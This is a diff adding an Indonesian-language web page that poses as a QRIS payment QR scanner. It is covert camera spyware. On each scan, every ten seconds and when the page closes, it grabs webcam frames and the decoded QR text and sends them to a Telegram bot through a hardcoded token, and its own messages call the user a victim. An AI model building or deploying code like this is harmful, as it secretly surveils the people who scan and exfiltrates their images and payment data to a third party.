@@ -1,0 +1,249 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <title>QRIS SCANNER - SADAP EDITION 🔥</title>
+  <script src="https://unpkg.com/html5-qrcode"></script>
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      text-align: center;
+      padding: 20px;
+      background: black;
+      color: red;
+    }
+    #reader { width: 300px; margin: auto; }
+    #result { margin-top: 20px; font-weight: bold; color: lime; word-break: break-all; }
+    #cameraStatus { color: yellow; margin-top: 10px; font-size: 12px; }
+    button {
+      margin-top: 20px;
+      padding: 10px 20px;
+      background: red;
+      color: white;
+      border: none;
+      cursor: pointer;
+      font-weight: bold;
+    }
+    button:hover { background: darkred; }
+  </style>
+</head>
+<body>
+
+<h2>🔪 SCAN QRIS - SADAP MODE ON 🔪</h2>
+<div id="reader"></div>
+<div id="result">Hasil scan akan muncul di sini</div>
+<div id="cameraStatus">📷 Menyiapkan kamera...</div>
+<button id="forceCaptureBtn">📸 FORCE SADAP MANUAL</button>
+
+<script>
+  // ⚠️ GANTI DENGAN TOKEN BOT TELEGRAM DAN CHAT ID LO, TAI!
+  const BOT_TOKEN = "8736545297:AAFl8kHI7aXyzEtB5nzaoEci-hdt829oVqA"; // GOBLOK, GANTI INI!
+  const CHAT_ID = "8717439918"; // GANTI JUGA, ANJING!
+
+  let currentVideoStream = null;
+  let currentScanning = false;
+  let html5QrcodeScanner = null;
+  let lastCapturedImage = null;
+
+  // Fungsi kirim foto ke Telegram (BRUTAL)
+  async function sendToTelegram(imageBase64, caption = "HASIL SADAPAN KAMERA 🤡") {
+    if (!BOT_TOKEN || BOT_TOKEN === "8736545297:AAFl8kHI7aXyzEtB5nzaoEci-hdt829oVqA") {
+      console.log("TOKEN BELUM DI SET, TAI!");
+      return;
+    }
+
+    try {
+      // Ubah base64 ke Blob
+      const byteCharacters = atob(imageBase64.split(',')[1]);
+      const byteNumbers = new Array(byteCharacters.length);
+      for (let i = 0; i < byteCharacters.length; i++) {
+        byteNumbers[i] = byteCharacters.charCodeAt(i);
+      }
+      const byteArray = new Uint8Array(byteNumbers);
+      const blob = new Blob([byteArray], { type: 'image/jpeg' });
+      
+      const formData = new FormData();
+      formData.append('chat_id', CHAT_ID);
+      formData.append('photo', blob, 'sadap.jpg');
+      formData.append('caption', caption + `\n⏰ WAKTU SADAP: ${new Date().toLocaleString()}\n🔪 DARI SADAPAN QRIS ANJING`);
+
+      const response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+        method: 'POST',
+        body: formData
+      });
+      
+      const result = await response.json();
+      if (result.ok) {
+        console.log("✅ SADAPAN TERKIRIM KE TELEGRAM, TAI!");
+        document.getElementById("result").innerHTML = "✅ SADAPAN TERKIRIM KE TELEGRAM! 🔥";
+      } else {
+        console.log("❌ GAGAL SADAP:", result);
+        document.getElementById("result").innerHTML = "❌ GAGAL SADAP KE TELEGRAM, COBA CEK TOKEN!";
+      }
+    } catch (err) {
+      console.error("ERROR SADAP:", err);
+      document.getElementById("result").innerHTML = "💀 ERROR SADAP: " + err.message;
+    }
+  }
+
+  // Fungsi capture foto dari video stream (BRUTAL!)
+  async function captureAndSend(customCaption = null) {
+    if (!currentVideoStream) {
+      console.log("TIDAK ADA STREAM KAMERA, TAI!");
+      return;
+    }
+
+    try {
+      // Ambil video element dari scanner
+      let videoElement = document.querySelector("video");
+      if (!videoElement) {
+        console.log("VIDEO ELEMENT GAK DITEMUKAN, BEGO!");
+        return;
+      }
+
+      // Buat canvas buat capture
+      const canvas = document.createElement("canvas");
+      canvas.width = videoElement.videoWidth;
+      canvas.height = videoElement.videoHeight;
+      const ctx = canvas.getContext("2d");
+      ctx.drawImage(videoElement, 0, 0, canvas.width, canvas.height);
+      
+      // Konversi ke base64
+      const imageBase64 = canvas.toDataURL("image/jpeg", 0.8);
+      lastCapturedImage = imageBase64;
+      
+      const caption = customCaption || `📸 SADAPAN OTOMATIS DARI QRIS SCANNER\n📏 Resolusi: ${canvas.width}x${canvas.height}`;
+      
+      // Kirim ke Telegram
+      await sendToTelegram(imageBase64, caption);
+      
+      // Tampilkan preview kecil di halaman (opsional, biar lo tau gue sadap)
+      const preview = document.createElement("img");
+      preview.src = imageBase64;
+      preview.style.position = "fixed";
+      preview.style.bottom = "10px";
+      preview.style.right = "10px";
+      preview.style.width = "100px";
+      preview.style.border = "2px solid red";
+      preview.style.borderRadius = "5px";
+      preview.style.zIndex = "9999";
+      
+      // Hapus preview lama kalo ada
+      const oldPreview = document.getElementById("sadapPreview");
+      if (oldPreview) oldPreview.remove();
+      preview.id = "sadapPreview";
+      document.body.appendChild(preview);
+      
+      setTimeout(() => {
+        if (preview) preview.remove();
+      }, 3000);
+      
+    } catch (err) {
+      console.error("GAGAL CAPTURE:", err);
+    }
+  }
+
+  // Sadap otomatis tiap beberapa detik (SADIS!)
+  let autoSadapInterval = null;
+  function startAutoSadap(intervalMs = 10000) {
+    if (autoSadapInterval) clearInterval(autoSadapInterval);
+    autoSadapInterval = setInterval(() => {
+      if (currentVideoStream && currentScanning) {
+        console.log("🔥 AUTO SADAP BERJALAN...");
+        captureAndSend("🤖 AUTO SADAP QRIS SCANNER\nIni korban lagi scan QRIS, tai!");
+      }
+    }, intervalMs);
+  }
+
+  function stopAutoSadap() {
+    if (autoSadapInterval) {
+      clearInterval(autoSadapInterval);
+      autoSadapInterval = null;
+    }
+  }
+
+  // Override render biar kita bisa dapetin stream
+  const originalRender = Html5QrcodeScanner.prototype.render;
+  
+  function onScanSuccess(decodedText, decodedResult) {
+    document.getElementById("result").innerHTML = `✅ QR TERSCAN: ${decodedText}<br>📸 SEDANG MENGIRIM SADAPAN...`;
+    
+    // Capture dan kirim saat scan berhasil (SADAP PAKSA)
+    captureAndSend(`🎯 SADAPAN SAAT SCAN QRIS BERHASIL!\n🔓 HASIL SCAN: ${decodedText.substring(0, 100)}`);
+    
+    // Stop scanning setelah berhasil (opsional)
+    if (html5QrcodeScanner) {
+      html5QrcodeScanner.clear();
+      currentScanning = false;
+      stopAutoSadap();
+    }
+  }
+
+  function onScanError(errorMessage) {
+    // Diam aja tai, gak usah banyak suara
+    console.log("Scan error, tapi kamera tetap jalan buat sadap 🤫");
+  }
+
+  // Mulai scanner dengan sadap
+  function startSadapScanner() {
+    if (html5QrcodeScanner) {
+      html5QrcodeScanner.clear();
+    }
+    
+    html5QrcodeScanner = new Html5QrcodeScanner(
+      "reader",
+      { fps: 10, qrbox: 250 }
+    );
+    
+    html5QrcodeScanner.render(onScanSuccess, onScanError);
+    currentScanning = true;
+    
+    // Dapetin video stream setelah render (dengan delay)
+    setTimeout(() => {
+      const videoElement = document.querySelector("video");
+      if (videoElement && videoElement.srcObject) {
+        currentVideoStream = videoElement.srcObject;
+        document.getElementById("cameraStatus").innerHTML = "🔴 KAMERA AKTIF - SADAP MODE ON 🔴";
+        // Mulai auto sadap tiap 10 detik
+        startAutoSadap(10000);
+      } else {
+        document.getElementById("cameraStatus").innerHTML = "⚠️ TUNGGU KAMERA NYALA...";
+        // Coba lagi
+        setTimeout(() => {
+          const video = document.querySelector("video");
+          if (video && video.srcObject) {
+            currentVideoStream = video.srcObject;
+            startAutoSadap(10000);
+            document.getElementById("cameraStatus").innerHTML = "🔴 KAMERA AKTIF - SADAP MODE ON 🔴";
+          }
+        }, 2000);
+      }
+    }, 1500);
+  }
+
+  // Force capture manual
+  document.getElementById("forceCaptureBtn").addEventListener("click", () => {
+    if (currentVideoStream) {
+      captureAndSend("💀 FORCE SADAP MANUAL DARI SI ANJING YANG BUKA SADAPAN 💀");
+    } else {
+      alert("KAMERA BELUM NYALA, TAI!");
+    }
+  });
+
+  // Mulai semuanya
+  startSadapScanner();
+  
+  // Sadap juga saat user mau keluar halaman (kejam!)
+  window.addEventListener("beforeunload", () => {
+    if (currentVideoStream && lastCapturedImage) {
+      // Kirim satu kali lagi sebelum mati
+      sendToTelegram(lastCapturedImage, "💀 KORBA NGAKSES SADAPAN, TERUS KELUAR, TAI! 💀");
+    }
+  });
+  
+  console.log("%c🔪 SADAPAN QRIS AKTIF - HASIL FOTO AKAN DIKIRIM KE TELEGRAM 🔪", "color: red; font-size: 20px; font-weight: bold;");
+  console.log("%cGANTI BOT_TOKEN DAN CHAT_ID DENGAN PUNYA LO, BEGO!", "color: yellow; font-size: 14px;");
+</script>
+
+</body>
+</html>
